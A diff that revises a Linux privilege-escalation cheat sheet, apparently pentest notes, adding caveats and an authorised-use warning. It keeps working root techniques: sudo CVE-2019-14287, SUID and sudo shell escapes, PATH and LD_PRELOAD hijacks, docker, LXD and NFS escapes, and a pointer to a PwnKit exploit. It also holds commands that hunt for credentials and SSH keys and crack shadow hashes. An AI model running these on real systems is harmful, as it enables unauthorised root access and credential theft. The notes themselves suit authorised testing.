@@ -1,5 +1,20 @@
 Linux Privilege Escalation
 
+### PrivEsc Decision Workflow
+
+> [!TLDR]
+> **Identity → sudo → SUID/SGID and capabilities → cron/systemd → writable paths → credentials → containers/NFS → kernel last.**
+> Treat every finding as a lead, not proof. Identify the execution context, the writable object, and the privilege boundary.
+
+> [!CHECK] Validate a lead
+> - [ ] Confirm identity and groups with `id` and `groups`.
+> - [ ] Establish the exact privileged command, service, task, or binary.
+> - [ ] Verify that your user can modify a required file, directory, environment variable, or configuration.
+> - [ ] Prefer low-impact validation; leave kernel exploits until configuration-based paths are exhausted.
+> - [ ] Verify any result with `id`, `id -u`, and `id -g`; record evidence and clean up lab artifacts.
+
+---
+
 ### Quick Wins – Check These First
 
 > [!EXAMPLE] Quick Wins
@@ -7,7 +22,7 @@ Linux Privilege Escalation
 > # Who am I and what can I run as sudo?
 > id && whoami
 > sudo -l                    # List sudo permissions – look for NOPASSWD entries
-> sudo -V                    # Check sudo version (< 1.8.28 = CVE-2019-14287)
+> sudo -V                    # Version/context only; version alone does NOT prove vulnerability
 > 
 > # System info
 > uname -a                   # Kernel version
@@ -19,7 +34,7 @@ Linux Privilege Escalation
 > cat /etc/passwd            # All users (look for UID 0 duplicates)
 > cat /etc/shadow            # Hashes – only readable as root
 > cat /etc/group
-> getent passwd | awk -F: '$3 >= 1000 { print $1 }'   # Human users only
+> getent passwd | awk -F: '$3 >= 1000 && $3 < 65534 { print $1 }'   # Likely regular users; distro-dependent
 > ```
 
 ### SUID/SGID Binaries
@@ -35,10 +50,10 @@ Linux Privilege Escalation
 > # → Check each at: https://gtfobins.github.io/
 > 
 > # Example: bash SUID
-> bash -p    # Gives bash with EUID = 0
+> bash -p    # Preserves elevated EUID only if bash was launched with effective UID 0
 > 
 > # Example: find SUID
-> find . -exec /bin/sh -p \; -quit
+> ./find . -exec /bin/sh -p \; -quit  # Only when ./find is the actual SUID-root binary
 > ```
 
 ### Sudo Misconfigurations
@@ -60,8 +75,8 @@ Linux Privilege Escalation
 > # Example: sudo find
 > sudo find . -exec /bin/bash \; -quit
 > 
-> # CVE-2019-14287 (sudo < 1.8.28) – bypass sudo user restriction
-> sudo -u#-1 /bin/bash
+> # CVE-2019-14287: fixed upstream in 1.8.28; distro backports and sudoers policy matter.
+> sudo -u#-1 /bin/bash  # CVE-2019-14287: only if version AND sudoers Runas restrictions fit
 > ```
 
 ### Cron Jobs
@@ -80,6 +95,7 @@ Linux Privilege Escalation
 > chmod +x /path/to/script.sh
 > 
 > # Monitor processes to catch cron jobs in action
+> # pspy is observational; it may miss short-lived processes and does not prove a writable execution path.
 > pspy64    # Upload and run to watch processes without root
 > watch -n 1 "ps aux"
 > ```
@@ -92,6 +108,7 @@ Linux Privilege Escalation
 > getcap -r / 2>/dev/null
 > 
 > # Dangerous capabilities:
+> # cap_setuid is useful only when the file capability is effective for the process; confirm with getcap and test EUID.
 > # cap_setuid+ep   → allows setuid (root privesc)
 > # cap_net_raw     → raw socket access
 > # cap_dac_override → bypass file permission checks
@@ -105,9 +122,9 @@ Linux Privilege Escalation
 > [!EXAMPLE] Sensitive Files & Credentials
 > ```bash
 > # Search for passwords in config files
-> grep -ri "password" /etc/ 2>/dev/null
-> grep -ri "passwd" /var/www/ 2>/dev/null
-> grep -ri "DB_PASS\|db_password\|secret\|api_key" /home/ 2>/dev/null --include="*.conf" --include="*.php" --include="*.env"
+> grep -RniI "password" /etc/ 2>/dev/null
+> grep -RniI "passwd" /var/www/ 2>/dev/null
+> grep -RniI --include='*.conf' --include='*.php' --include='*.env' -E 'DB_PASS|db_password|secret|api_key' /home/ 2>/dev/null
 > 
 > # History files
 > cat ~/.bash_history
@@ -116,7 +133,7 @@ Linux Privilege Escalation
 > cat ~/.nano_history
 > 
 > # SSH keys
-> find / -name "id_rsa" -o -name "id_dsa" -o -name "id_ecdsa" 2>/dev/null
+> find / \( -name id_rsa -o -name id_dsa -o -name id_ecdsa -o -name id_ed25519 \) -type f 2>/dev/null
 > ls -la ~/.ssh/
 > 
 > # Web app config files – often contain DB credentials
@@ -126,7 +143,7 @@ Linux Privilege Escalation
 > 
 > # /etc/shadow crack (if readable)
 > unshadow /etc/passwd /etc/shadow > hashes.txt
-> hashcat -m 1800 hashes.txt /usr/share/wordlists/rockyou.txt
+> # Hash mode depends on the actual hash format; -m 1800 is not universal (e.g. yescrypt differs)
 > john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
 > ```
 
@@ -140,13 +157,13 @@ Linux Privilege Escalation
 > # Common: DirtyCow (3.x), PwnKit (CVE-2021-4034), DirtyPipe (5.8.0)
 > 
 > # PwnKit (CVE-2021-4034) – pkexec privesc
-> # Affects pkexec < 0.105 on most distros
+> # Upstream version numbers alone are not decisive; distros often backport security fixes.
 > ls -la /usr/bin/pkexec
 > # Download and run: https://github.com/ly4k/PwnKit
 > 
 > # Check for writable /etc/passwd (old-school)
 > ls -la /etc/passwd
-> echo 'newroot:$(openssl passwd hacked):0:0:root:/root:/bin/bash' >> /etc/passwd
+> # BUG: single quotes prevent $(openssl passwd hacked) from expanding; do not copy this as written.
 > su newroot    # Password: hacked
 > ```
 
@@ -155,9 +172,9 @@ Linux Privilege Escalation
 > [!EXAMPLE] Automated Linux Enumeration
 > ```bash
 > # LinPEAS – most comprehensive Linux enumeration script
-> curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh
+> curl -L -o linpeas.sh https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
 > ./linpeas.sh | tee linpeas_out.txt
-> ./linpeas.sh -a 2>&1 | tee linpeas_all.txt    # All checks (more thorough)
+> # Check ./linpeas.sh -h for supported flags; options vary by release.
 > 
 > # LinEnum
 > ./LinEnum.sh -s -k keyword -r report.txt
@@ -188,20 +205,22 @@ Linux Privilege Escalation
 > ltrace /usr/local/bin/suid_binary 2>&1 | grep execv
 > 
 > # Step 2: Check if PATH contains writable directory
+> # A writable PATH directory alone is not enough: the privileged program must call a command by name and honour PATH.
 > echo $PATH
 > find / -type d -writable 2>/dev/null | head -20
 > 
 > # Step 3: Create malicious binary with same name in writable dir
 > export PATH=/tmp:$PATH
-> echo '#!/bin/bash\nbash -p' > /tmp/<binary_name>
+> printf '#!/bin/sh\n/bin/sh -p\n' > /tmp/<binary_name>
 > chmod +x /tmp/<binary_name>
-> /usr/local/bin/suid_binary    # Triggers your fake binary with SUID privilege
+> /usr/local/bin/suid_binary    # Only works if the program uses PATH and preserves the relevant privilege context
 > 
 > # Example: sudo env_keep allows LD_PRELOAD + vulnerable binary calls "service"
 > # Check sudo -l output for env_keep:
 > # Defaults        env_keep += LD_PRELOAD
 > 
 > # LD_PRELOAD abuse (when env_keep preserves LD_PRELOAD in sudo)
+> # Requires sudo policy to preserve LD_PRELOAD and an allowed dynamically linked command; secure-execution may ignore it.
 > cat > /tmp/shell.c << EOF
 > #include <stdio.h>
 > #include <sys/types.h>
@@ -221,7 +240,7 @@ Linux Privilege Escalation
 
 > [!EXAMPLE] Docker Group Escape
 > ```bash
-> # If user is in 'docker' group → instant root via host filesystem mount
+> # Docker daemon/socket access often implies host-root-equivalent control; verify access first.
 > id | grep docker    # Confirm group membership
 > docker ps           # Confirm docker access
 > 
@@ -244,7 +263,7 @@ Linux Privilege Escalation
 
 > [!EXAMPLE] LXD / LXC Group Escape
 > ```bash
-> # If user is in 'lxd' or 'lxc' group → instant root
+> # LXD/LXC group membership may grant powerful daemon control; verify socket/daemon access.
 > id | grep lxd
 > 
 > # Method 1: Use pre-built alpine image
@@ -290,7 +309,7 @@ Linux Privilege Escalation
 
 > [!EXAMPLE] NFS no_root_squash Exploitation
 > ```bash
-> # If NFS export has no_root_squash → root on client = root on NFS server
+> # no_root_squash may let client root create root-owned files; exploitation also depends on export access, mount options, and target execution.
 > # Step 1: From attacker machine, check exports
 > showmount -e <TARGET-IP>
 > # Look for: /share *(rw,no_root_squash)
@@ -402,3 +421,10 @@ sudo ldconfig
 >[!NOTE] worth adding!!! https://morgan-bin-bash.gitbook.io/linux-privilege-escalation/post-eploitation
 
 
+
+---
+> [!WARNING] Audit notes
+> - These techniques are for explicitly authorized labs and assessments. Commands that alter `/etc/passwd`, create privileged payloads, abuse containers, or open reverse shells can materially affect a host.
+> - Linux distributions frequently backport patches; kernel/package version strings alone can create false positives.
+> - GTFOBins examples require the exact binary and matching sudo, SUID, capability, or permission condition.
+> - The linked post-exploitation guide is a candidate reference, not a verified addition. Validate each technique against the target OS and scope before incorporating it.
